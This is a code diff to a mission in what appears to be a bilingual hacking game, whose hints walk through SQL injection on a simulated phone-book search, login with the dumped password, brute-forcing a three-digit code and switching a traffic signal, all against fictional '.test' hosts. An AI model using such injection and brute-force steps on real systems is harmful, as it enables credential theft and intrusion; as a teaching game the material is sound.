@@ -1,3 +1,4 @@
+import { got } from '../steps';
 import { setPhase } from '../common';
 import { cookies, json, notFound, readBody, text } from '../../net/http';
 import { query, SqlError, type Db } from '../../net/sql';
@@ -27,17 +28,29 @@ export const directory: Mission = {
     {
       en: 'A quote in the search breaks it, and the error shows the query. The book returns two columns. What else can stand in them? Tables are listed in {{sqlite_master}}',
       ru: 'Кавычка ломает поиск, а ошибка показывает запрос. Книга возвращает два столбца. Что ещё можно в них положить? Список таблиц лежит в {{sqlite_master}}',
+      done: got(/CREATE TABLE accounts/),
     },
     {
-      en: '{{curl "http://book.kremen.test/search?name=x\' UNION SELECT login, pass FROM accounts --"}} gives the passwords. After the login comes a code of three digits, and nobody counts the attempts.',
-      ru: '{{curl "http://book.kremen.test/search?name=x\' UNION SELECT login, pass FROM accounts --"}} отдаст пароли. После входа спросят код из трёх цифр, и попытки никто не считает.',
+      en: `{{curl "http://book.kremen.test/search?name=x' UNION SELECT login, pass FROM accounts --"}} gives the passwords.`,
+      ru: `{{curl "http://book.kremen.test/search?name=x' UNION SELECT login, pass FROM accounts --"}} отдаст пароли.`,
+      done: got(new RegExp(PASS)),
     },
     {
-      en: `{{curl -d "user=g.stone&pass=${PASS}" http://desk.kremen.test/login}} , {{fuzz 000..999 curl -d "code=FUZZ" http://desk.kremen.test/code}} , {{curl -d "signal=J01&phase=NS" http://desk.kremen.test/phase}}`,
-      ru: `{{curl -d "user=g.stone&pass=${PASS}" http://desk.kremen.test/login}} , {{fuzz 000..999 curl -d "code=FUZZ" http://desk.kremen.test/code}} , {{curl -d "signal=J01&phase=NS" http://desk.kremen.test/phase}}`,
+      en: `One of the two accounts belongs to an operator: {{curl -d "user=g.stone&pass=${PASS}" http://desk.kremen.test/login}}`,
+      ru: `Одна из двух учёток принадлежит оператору: {{curl -d "user=g.stone&pass=${PASS}" http://desk.kremen.test/login}}`,
+      done: got(/Password accepted/),
+    },
+    {
+      en: 'A code of three digits, and nobody counts the attempts: {{fuzz 000..999 curl -d "code=FUZZ" http://desk.kremen.test/code}}',
+      ru: 'Код из трёх цифр, и попытки никто не считает: {{fuzz 000..999 curl -d "code=FUZZ" http://desk.kremen.test/code}}',
+      done: got(/Good night/),
+    },
+    {
+      en: '{{curl -d "signal=M-01&phase=NS" http://desk.kremen.test/phase}}',
+      ru: '{{curl -d "signal=M-01&phase=NS" http://desk.kremen.test/phase}}',
     },
   ],
-  route: ['N0', 'J01', 'J02', 'J03', 'J04', 'J10', 'J16', 'J17', 'J18', 'E2'],
+  route: ['N0', 'M-01', 'M-02', 'M-03', 'M-04', 'M-10', 'M-16', 'M-17', 'M-18', 'E2'],
   from: { kind: 'office', name: { en: 'Exchange', ru: 'АТС' } },
   to: { kind: 'villa', name: { en: 'Cottage', ru: 'Коттедж' } },
   seed: 2,
@@ -124,7 +137,7 @@ GRANT SELECT ON people TO book;
             if (session !== 'half-1' || state === 'out') return text(401, 'Log in first.');
             if (String(body.code ?? '') !== CODE) return text(403, 'Wrong code.');
             state = 'in';
-            return text(200, 'Good night, g.stone. POST /phase signal=J01&phase=NS', { 'set-cookie': 'night=full-1' });
+            return text(200, 'Good night, g.stone. POST /phase signal=M-01&phase=NS', { 'set-cookie': 'night=full-1' });
           }
           if (session !== 'full-1' || state !== 'in') return text(401, 'Log in first.');
           return setPhase(ctx, String(body.signal ?? ''), body.phase);
